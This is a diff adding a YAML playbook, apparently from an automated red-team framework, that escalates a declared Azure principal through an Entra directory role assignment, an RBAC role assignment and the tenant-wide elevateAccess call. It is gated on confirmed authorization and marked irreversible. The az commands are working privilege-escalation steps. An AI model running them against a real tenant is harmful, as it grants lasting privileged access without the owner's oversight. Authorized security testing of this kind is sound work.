@@ -1,0 +1,72 @@
+id: azure-directory-role-escalation
+match:
+  asset_type:
+    - service
+  prior_state:
+    - target-authorization-confirmed
+    - cloud-provider
+vars:
+  - azure_principal_id
+  - azure_role_template_id
+  - azure_rbac_role
+  - azure_scope
+notes: "Escalates the declared principal {azure_principal_id} in the authorized tenant: an Entra directory role assignment, an Azure RBAC role assignment on {azure_scope}, and the tenant-level elevateAccess call. N4-5: loud, privileged and irreversible. Every step reports scripted/denied only. No LLM calls."
+noise: 5
+entry: admin
+produces:
+  - creds
+reversible: false
+preconditions:
+  - caller-holds-admin-role
+  - valid-credential
+steps:
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        set +e
+        url="https://graph.microsoft.com/v1.0/roleManagement/directory/roleAssignments"
+        body="{\"principalId\":\"{azure_principal_id}\",\"roleDefinitionId\":\"{azure_role_template_id}\",\"directoryScopeId\":\"/\"}"
+        if az rest --method post --url "$url" --headers 'Content-Type=application/json' --body "$body" -o none >/dev/null 2>&1; then
+          echo "directory_role_assignment=scripted"
+        else
+          echo "directory_role_assignment=denied"
+        fi
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        set +e
+        if az role assignment create --assignee-object-id {azure_principal_id} --assignee-principal-type ServicePrincipal --role "{azure_rbac_role}" --scope "{azure_scope}" -o none >/dev/null 2>&1; then
+          echo "rbac_assignment=scripted role={azure_rbac_role}"
+        else
+          echo "rbac_assignment=denied role={azure_rbac_role}"
+        fi
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        set +e
+        url="https://management.azure.com/providers/Microsoft.Authorization/elevateAccess?api-version=2015-07-01"
+        if az rest --method post --url "$url" -o none >/dev/null 2>&1; then
+          echo "elevate_access=scripted"
+        else
+          echo "elevate_access=denied"
+        fi
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        echo "identity_escalation_verify=scripted"
+    needs_llm: false
+    timeout_seconds: 20
+    continue_on_error: false
